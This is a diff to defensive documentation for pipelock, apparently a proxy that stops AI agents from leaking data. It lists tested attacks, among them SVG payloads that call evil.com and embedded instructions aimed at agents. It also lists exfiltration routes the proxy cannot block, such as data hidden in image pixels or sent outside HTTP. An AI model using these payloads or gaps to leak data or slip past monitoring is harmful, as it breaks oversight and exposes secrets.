@@ -202,7 +202,7 @@ These techniques use media responses or SVG content to deliver payloads.
 
 | Technique | Example | Status | How |
 |-----------|---------|--------|-----|
-| EXIF metadata exfiltration | Secret in JPEG EXIF comment field | Tested | JPEG APP1/APP2/APP13 segments stripped; PNG tEXt/iTXt/zTXt/eXIf chunks stripped |
+| EXIF metadata exfiltration | Secret in JPEG EXIF comment field | Tested | JPEG, PNG, WebP and GIF are rebuilt from the parts needed to draw them; metadata, comments and unknown fields are dropped |
 | SVG foreignObject injection | `<foreignObject>` with embedded HTML instructions | Tested | Whole SVG refused (403, `media_policy`); `<foreignObject>` is not on the drawing allowlist |
 | SVG event handler injection | `<rect onload="fetch('evil.com')">` | Tested | Whole SVG refused (403, `media_policy`); any `on*` attribute fails validation |
 | SVG external reference | `<use xlink:href="https://evil.com/x.svg">` | Tested | Whole SVG refused (403, `media_policy`); an external fetching reference fails validation, local `#id` references are accepted |
@@ -224,7 +224,7 @@ These are things pipelock does not protect against. If your threat model include
 | **Process-level attacks** | Pipelock is a network proxy, not a sandbox. If the agent can exec arbitrary processes, those processes can bypass the proxy. | Pair with an OS sandbox (Docker, gVisor, Firecracker). See [comparison](comparison.md). |
 | **Non-HTTP exfiltration** | Agent writes to cloud-synced folder, clipboard, stdout, or subprocess that doesn't use the proxy. | Container network isolation (see [deployment recipes](guides/deployment-recipes.md)). |
 | **Model compromise** | If the model itself is fine-tuned to be malicious, pipelock can't distinguish legitimate from malicious intent. | Defense in depth. Pipelock catches the network-visible symptoms. |
-| **Steganography (pixel-level)** | Data hidden in image pixels, timing channels, or LSBs of audio/video. | Beyond content inspection. Requires specialized analysis. Media policy strips EXIF/XMP/IPTC/ICC metadata from JPEG and text/eXIf chunks from PNG (eliminating metadata-based steganography), but pixel-level encoding remains out of scope. |
+| **Steganography in image data** | Data hidden in image pixels, timing channels, or LSBs of audio/video. | Beyond content inspection. Requires specialized analysis. Media policy drops metadata from JPEG, PNG, WebP and GIF. It keeps palettes, decoding tables and compressed image data, so data hidden in unused entries, in leftover bytes inside the compressed data, or in the pixels remains. |
 
 ### Architectural Limits
 
